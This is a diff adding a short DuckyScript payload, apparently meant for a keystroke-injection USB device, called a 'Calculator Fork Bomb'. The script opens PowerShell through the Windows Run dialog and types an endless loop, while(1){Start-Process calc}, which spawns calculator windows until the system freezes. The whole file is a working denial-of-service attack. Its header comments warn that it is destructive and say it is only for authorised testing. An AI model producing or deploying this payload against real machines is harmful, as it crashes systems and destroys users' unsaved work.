@@ -1,0 +1,16 @@
+REM Calculator Fork Bomb
+REM WARNING: EXTREMELY DESTRUCTIVE! WILL CRASH THE SYSTEM!
+REM Spawns infinite calculator windows until system freezes
+REM Target: Windows
+REM NOTE: ONLY use on systems you own or have explicit authorization to test
+REM WILL CAUSE SYSTEM FREEZE/CRASH - UNSAVED WORK WILL BE LOST!
+
+DELAY 2000
+GUI r
+DELAY 500
+STRING powershell
+ENTER
+DELAY 1000
+REM Infinite loop spawning calculator instances
+STRING while(1){Start-Process calc}
+ENTER
